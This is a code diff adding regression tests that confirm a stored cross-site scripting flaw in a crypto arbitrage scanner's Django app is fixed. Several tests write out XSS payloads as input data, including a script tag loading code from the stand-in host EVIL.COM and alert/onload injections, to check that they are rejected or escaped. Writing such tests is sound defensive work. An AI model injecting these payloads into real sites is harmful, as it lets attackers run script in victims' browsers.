@@ -215,6 +215,155 @@ class MVPIntegrationTests(TestCase):
         self.assertContains(resp, 'Timeout while fetching tickers')
         self.assertContains(resp, 'История сканов')
 
+    # ------------------------------------------------------------------
+    # H-04: Stored XSS remediation — regression tests
+    # ------------------------------------------------------------------
+
+    def test_h04_api_scan_rejects_malicious_symbol_payload(self):
+        """POST /api/arbitrage/scan/ with uppercase XSS payload returns 400, no job/ArbScan."""
+        malicious = '</SCRIPT><SCRIPT SRC=//EVIL.COM/X.JS></SCRIPT>'
+        resp = self.client.post(
+            '/api/arbitrage/scan/',
+            data=json.dumps({
+                'exchanges': ['binance'],
+                'symbols': [malicious],
+            }),
+            content_type='application/json',
+        )
+        self.assertEqual(resp.status_code, 400)
+        self.assertEqual(LabJob.objects.count(), 0)
+        self.assertEqual(ArbScan.objects.count(), 0)
+
+    def test_h04_scanner_rejects_invalid_symbols_before_fetch(self):
+        """CrossExchangeArbitrageScanner.scan rejects invalid symbols before _fetch_exchange_snapshot."""
+        from apps.strategies.arbitrage import validate_arb_symbol, validate_arb_symbols
+
+        # Valid symbols pass
+        self.assertEqual(validate_arb_symbol('BTC/USDT:USDT'), 'BTC/USDT:USDT')
+        self.assertEqual(validate_arb_symbol('btc/usdt'), 'BTC/USDT')
+        self.assertEqual(validate_arb_symbol('ETH-USD'), 'ETH-USD')
+        self.assertEqual(validate_arb_symbols(['BTC/USDT:USDT', 'ETH/USDT']), ['BTC/USDT:USDT', 'ETH/USDT'])
+
+        # Malicious/invalid symbols rejected
+        for bad in (
+            '</SCRIPT><SCRIPT SRC=//EVIL.COM/X.JS></SCRIPT>',
+            '<script>alert(1)</script>',
+            'BTC/USDT&EVIL',
+            'BTC/USDT"onload=alert(1)',
+            "BTC/USDT'",
+            'BTC/USDT`',
+            'BTC/USDT evil',
+            'BTC/USDT\tevil',
+            'BTC/USDT\nevil',
+            '',
+            '   ',
+            'A' * 200,  # too long
+        ):
+            with self.subTest(bad=bad[:40]):
+                with self.assertRaises(ValueError):
+                    validate_arb_symbol(bad)
+
+        # scan() rejects before calling _fetch_exchange_snapshot
+        with patch('apps.strategies.arbitrage._fetch_exchange_snapshot') as mock_fetch:
+            with self.assertRaises(ValueError):
+                CrossExchangeArbitrageScanner.scan(
+                    exchanges=['binance'],
+                    symbols=['</SCRIPT><SCRIPT SRC=//EVIL.COM/X.JS></SCRIPT>'],
+                )
+            mock_fetch.assert_not_called()
+
+    def test_h04_execute_arb_scan_rejects_malicious_scanner_result(self):
+        """_execute_arb_scan with mocked malicious scanner result raises ValueError, no ArbScan row."""
+        account = ExchangeAccount.objects.create(
+            user=self.user, name='Bybit', exchange_id='bybit',
+        )
+        job, _ = LabJobManager.enqueue_or_reuse(
+            kind='arb_scan', account=account, user_id=self.user.id,
+            params={'exchanges': ['binance'], 'symbols': ['BTC/USDT:USDT']},
+        )
+        malicious_payload = {
+            'exchanges': ['binance'],
+            'symbols': ['</SCRIPT><SCRIPT SRC=//EVIL.COM/X.JS></SCRIPT>'],
+            'quotes_count': 2,
+            'exchange_errors': {},
+            'price_opportunities': [{'symbol': '</SCRIPT><SCRIPT SRC=//EVIL.COM/X.JS></SCRIPT>', 'actionable': True}],
+            'funding_opportunities': [],
+            'scanned_at': '12:00:00 UTC',
+            'created_at': '2026-11-28T12:00:00+00:00',
+        }
+        with patch(
+            'apps.accounts.models.SystemGlobalSettings.get_settings',
+        ), patch(
+            'apps.strategies.arbitrage.CrossExchangeArbitrageScanner.scan',
+            return_value=malicious_payload,
+        ):
+            with self.assertRaises(ValueError):
+                LabJobManager._execute_arb_scan(job)
+        self.assertEqual(ArbScan.objects.count(), 0)
+
+    def test_h04_legacy_arb_scan_row_cannot_break_out_of_script(self):
+        """Legacy ArbScan row with malicious payload renders safely via json_script."""
+        malicious = '</SCRIPT><SCRIPT SRC=//EVIL.COM/X.JS></SCRIPT>'
+        ArbScan.objects.create(
+            quotes_count=1,
+            payload_json={
+                'scanned_at': '12:00:00 UTC',
+                'symbols': [malicious],
+                'price_opportunities': [{'symbol': malicious, 'actionable': False}],
+                'funding_opportunities': [],
+                'exchange_errors': {},
+            },
+            exchange_errors={},
+        )
+        resp = self.client.get('/arbitrage/')
+        self.assertEqual(resp.status_code, 200)
+        html = resp.content.decode('utf-8')
+
+        # No literal executable closing-script payload (case-insensitive)
+        self.assertNotIn('</script><script src=//evil.com', html.lower())
+
+        # Template no longer uses cached_scan_json|safe
+        self.assertNotIn('cached_scan_json|safe', html)
+
+        # Extract the json_script content and verify it is safe
+        import re as _re
+        m = _re.search(
+            r'<script id="cached-scan-data" type="application/json">(.*?)</script>',
+            html, _re.DOTALL,
+        )
+        self.assertIsNotNone(m, 'json_script element not found')
+        json_content = m.group(1)
+        # No raw < or > characters in the JSON content
+        self.assertNotIn('<', json_content)
+        self.assertNotIn('>', json_content)
+        # Parseable JSON
+        parsed = json.loads(json_content)
+        self.assertIsInstance(parsed, dict)
+        # Malicious string present only as inert data (escaped)
+        self.assertIn('EVIL.COM', json_content)
+
+    def test_h04_non_staff_enqueue_behavior_preserved(self):
+        """Non-staff users can still enqueue scans with valid symbols."""
+        self.assertFalse(self.user.is_staff)
+        with patch.object(
+            LabJobManager, 'enqueue_or_reuse',
+            wraps=LabJobManager.enqueue_or_reuse,
+        ) as enqueue:
+            resp = self.client.post(
+                '/api/arbitrage/scan/',
+                data=json.dumps({
+                    'exchanges': ['binance'],
+                    'symbols': ['BTC/USDT:USDT'],
+                    'sync': True,
+                }),
+                content_type='application/json',
+            )
+        self.assertEqual(resp.status_code, 202)
+        self.assertFalse(enqueue.call_args.kwargs['run_sync'])
+        job = LabJob.objects.get(id=resp.json()['job_id'])
+        self.assertNotEqual(job.status, 'DONE')
+
+
     def test_knowledge_page_and_rag_api(self):
         with tempfile.TemporaryDirectory() as tmp:
             with patch('apps.decision.rag._memory_root', return_value=Path(tmp)):
